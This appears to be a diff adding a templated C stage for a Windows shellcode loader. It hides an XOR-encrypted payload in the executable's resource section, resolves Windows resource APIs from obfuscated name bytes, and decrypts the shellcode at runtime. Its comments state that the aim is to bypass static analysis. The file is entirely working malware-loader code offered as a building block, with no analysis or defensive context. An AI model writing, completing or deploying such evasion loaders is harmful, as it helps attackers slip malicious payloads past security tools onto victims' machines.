@@ -1,0 +1,135 @@
+// Slot 1: Resource Obfuscation with XOR Encryption
+// Hide shellcode in .rsrc section and encrypt it with XOR
+// Load and decrypt at runtime to bypass static analysis
+
+#include <windows.h>
+#include <stdio.h>
+#include <string.h>
+
+// XOR decryption for resource content
+void xor_decrypt_resource(unsigned char* data, size_t len, unsigned char key) {
+    for (size_t i = 0; i < len; i++) {
+        data[i] ^= key;
+    }
+}
+
+// Load shellcode from resource section using dynamically resolved APIs
+typedef HRSRC   (WINAPI* pfn_fr)(HMODULE, LPCSTR, LPCSTR);
+typedef HGLOBAL (WINAPI* pfn_lr)(HMODULE, HRSRC);
+typedef LPVOID  (WINAPI* pfn_lock)(HGLOBAL);
+typedef DWORD   (WINAPI* pfn_sz)(HMODULE, HRSRC);
+
+unsigned char* load_shellcode_from_resource(PayloadContext* ctx, unsigned int resource_id, size_t* out_len) {
+    HMODULE hModule = GetModuleHandle(NULL);
+    if (!hModule) {
+        DBG("[DEBUG] Failed to get module handle\n");
+        return NULL;
+    }
+
+    const unsigned char enc_fr[] = { 0x1d, 0x32, 0x35, 0x3f, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e, 0x1a };
+    const unsigned char enc_lr[] = { 0x17, 0x34, 0x3a, 0x3f, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
+    const unsigned char enc_lock[] = { 0x17, 0x34, 0x38, 0x30, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
+    const unsigned char enc_sz[] = { 0x08, 0x32, 0x21, 0x3e, 0x34, 0x3d, 0x09, 0x3e, 0x28, 0x34, 0x2e, 0x29, 0x38, 0x3e };
+
+    pfn_fr   fn_fr   = (pfn_fr)resolve_core_api(enc_fr, sizeof(enc_fr));
+    pfn_lr   fn_lr   = (pfn_lr)resolve_core_api(enc_lr, sizeof(enc_lr));
+    pfn_lock fn_lock = (pfn_lock)resolve_core_api(enc_lock, sizeof(enc_lock));
+    pfn_sz   fn_sz   = (pfn_sz)resolve_core_api(enc_sz, sizeof(enc_sz));
+
+    if (!fn_fr || !fn_lr || !fn_lock || !fn_sz) {
+        DBG("[DEBUG] Failed to dynamically resolve resource APIs\n");
+        return NULL;
+    }
+
+    HRSRC hResource = fn_fr(hModule, MAKEINTRESOURCEA(resource_id), RT_RCDATA);
+    if (!hResource) {
+        DBG("[DEBUG] Failed to find resource ID %d\n", resource_id);
+        return NULL;
+    }
+
+    HGLOBAL hLoaded = fn_lr(hModule, hResource);
+    if (!hLoaded) {
+        DBG("[DEBUG] Failed to load resource\n");
+        return NULL;
+    }
+
+    unsigned char* pData = (unsigned char*)fn_lock(hLoaded);
+    if (!pData) {
+        DBG("[DEBUG] Failed to lock resource\n");
+        return NULL;
+    }
+
+    DWORD size = fn_sz(hModule, hResource);
+    if (out_len) {
+        *out_len = size;
+    }
+
+    // Allocate buffer and copy resource data using dynamic allocator
+    unsigned char* buffer = (unsigned char*)(ctx && ctx->alloc_local ? ctx->alloc_local(size, PAGE_READWRITE) : malloc(size));
+    if (buffer) {
+        memcpy(buffer, pData, size);
+        DBG("[DEBUG] Loaded %d bytes from resource dynamically\n", size);
+    }
+
+    return buffer;
+}
+
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1: Resource Obfuscation]\n");
+
+#if HAS_SHELLCODE
+#ifdef RESOURCE_OBFUSCATION
+    // Real resource loading implementation
+    size_t shellcode_size = 0;
+    unsigned char* shellcode = load_shellcode_from_resource(ctx, {{ resource_id | default(101) }}, &shellcode_size);
+
+    if (!shellcode) {
+        DBG("[ERROR] Failed to load shellcode from resource\n");
+        return;
+    }
+
+    DBG("[DEBUG] Shellcode loaded from resource (%zu bytes)\n", shellcode_size);
+    
+    // XOR decrypt for SLOT_1_01
+#ifdef SHELLCODE_XOR_KEY
+    unsigned char xor_key = SHELLCODE_XOR_KEY;
+    DBG("[DEBUG] Decrypting shellcode with XOR key: 0x%02X\n", xor_key);
+    xor_decrypt_resource(shellcode, shellcode_size, xor_key);
+    DBG("[DEBUG] Shellcode decrypted (%zu bytes)\n", shellcode_size);
+#endif
+
+    ctx->shellcode = shellcode;
+    ctx->shellcode_size = shellcode_size;
+    ctx->ready = true;
+    DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+#else
+    // Fallback: embed shellcode directly (static storage to prevent stack overflow)
+    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+    size_t shellcode_size = sizeof(raw_shellcode);
+
+    // Store in context with dynamic heap allocation
+    ctx->shellcode = (unsigned char*)(ctx->alloc_local ? ctx->alloc_local(shellcode_size, PAGE_READWRITE) : malloc(shellcode_size));
+    if (ctx->shellcode) {
+        memcpy(ctx->shellcode, raw_shellcode, shellcode_size);
+#ifdef SHELLCODE_XOR_KEY
+        unsigned char xor_key = SHELLCODE_XOR_KEY;
+        DBG("[DEBUG] Decrypting shellcode with XOR key: 0x%02X\n", xor_key);
+        for (size_t i = 0; i < shellcode_size; i++) {
+            ctx->shellcode[i] ^= xor_key;
+        }
+        DBG("[DEBUG] Shellcode decrypted (%zu bytes)\n", shellcode_size);
+#else
+        DBG("[DEBUG] Shellcode embedded directly (%zu bytes)\n", shellcode_size);
+#endif
+        ctx->shellcode_size = shellcode_size;
+        ctx->ready = true;
+        DBG("[CHECKPOINT:STAGE_1_PASSED]\n");
+    } else {
+        DBG("[DEBUG] Failed to allocate memory for shellcode in Stage 1\n");
+    }
+#endif
+#else
+    DBG("[DEBUG] No shellcode to process\n");
+    ctx->ready = true;
+#endif
+}
